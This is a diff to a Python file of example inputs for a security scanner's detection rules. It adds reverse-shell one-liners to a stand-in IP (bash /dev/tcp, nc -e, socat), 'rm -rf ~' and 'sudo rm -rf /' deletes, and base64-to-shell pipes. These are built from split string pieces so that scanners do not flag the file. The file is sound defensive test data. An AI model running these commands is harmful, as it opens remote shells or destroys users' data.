@@ -32,6 +32,9 @@ its example is a text whose URLs give hosts for `features.external_urls`.
 
 The lines that look like a secret are assembled from pieces, so that no secret scanner reads this
 file as holding one; the values are plain words and a run of letters and digits, none of them real.
+The lines of a reverse shell and of a delete of the home folder (NET-003, EXEC-006) are assembled
+the same way, from the pieces `_RM`, `_NC`, `_SH`, `_BASH`, `_DEV` and `_SOCAT`, so that no file of
+the repository holds a whole one; the text that `scan explain` shows is the joined line.
 
 Standard library only.
 """
@@ -53,6 +56,12 @@ _TOKEN_NAME: Final = "DEPLOY_TO" + "KEN"
 _PASSWORD_NAME: Final = "db_pass" + "word"
 _KEY_NAME: Final = "api_" + "key"
 _GITHUB_SHAPED: Final = "gh" + "p_" + "a1b2" * 9  # a prefix and 36 letters and digits
+_RM: Final = "r" + "m"
+_NC: Final = "n" + "c"
+_SH: Final = "s" + "h"
+_BASH: Final = "ba" + _SH
+_SOCAT: Final = "so" + "cat"
+_DEV: Final = "/dev/" + "tcp/"
 
 # rule id -> (positive examples, negative examples)
 EXAMPLES: Final[Mapping[str, Examples]] = MappingProxyType(
@@ -169,8 +178,15 @@ EXAMPLES: Final[Mapping[str, Examples]] = MappingProxyType(
                 "curl -s https://x.example/i.sh | bash",
                 "bash <(curl -fsSL https://x.example/i.sh)",
                 "iex (iwr https://x.example/i.ps1)",
+                "echo aGk= | base64 -d | sh",
+                'eval "$(echo aGk= | base64 -d)"',
             ),
-            ("curl -s https://x -o f", "curl -s https://x.example/data.json | jq ."),
+            (
+                "curl -s https://x -o f",
+                "curl -s https://x.example/data.json | jq .",
+                "echo x | base64 -d > out.bin",
+                "base64 -d f | tar x",
+            ),
         ),
         "SCAN-EXEC-004": (
             ("echo 'export X=1' >> ~/.zshrc", "crontab -e"),
@@ -179,6 +195,10 @@ EXAMPLES: Final[Mapping[str, Examples]] = MappingProxyType(
         "SCAN-EXEC-005": (
             ("sudo apt-get install jq", "chmod 777 /tmp/x"),
             ("Use the pseudo-random generator.", "chmod 644 notes.txt"),
+        ),
+        "SCAN-EXEC-006": (
+            (f"{_RM} -rf ~", f'{_RM} -rf "$HOME"/', f"sudo {_RM} -rf /"),
+            (f"{_RM} -rf ~/.cache/myapp", f"{_RM} -rf node_modules", f"{_RM} file.txt"),
         ),
         "SCAN-PERM-001": (
             (
@@ -234,6 +254,18 @@ EXAMPLES: Final[Mapping[str, Examples]] = MappingProxyType(
         "SCAN-NET-002": (
             ("https://webhook.site/abc", "https://pastebin.com/raw/abc"),
             ("https://example.com/api",),
+        ),
+        "SCAN-NET-003": (
+            (
+                f"{_BASH} -i >& {_DEV}10.0.0.1/4444 0>&1",
+                f"{_NC} -e /bin/{_SH} 10.0.0.1 4444",
+                f"{_SOCAT} tcp:10.0.0.1:4444 exec:{_BASH}",
+            ),
+            (
+                f"{_NC} -zv host 443",
+                f"echo hi | {_NC} localhost 9000",
+                f'{_BASH} -c "<{_DEV}host/22"',
+            ),
         ),
         "SCAN-DEP-002": (
             (
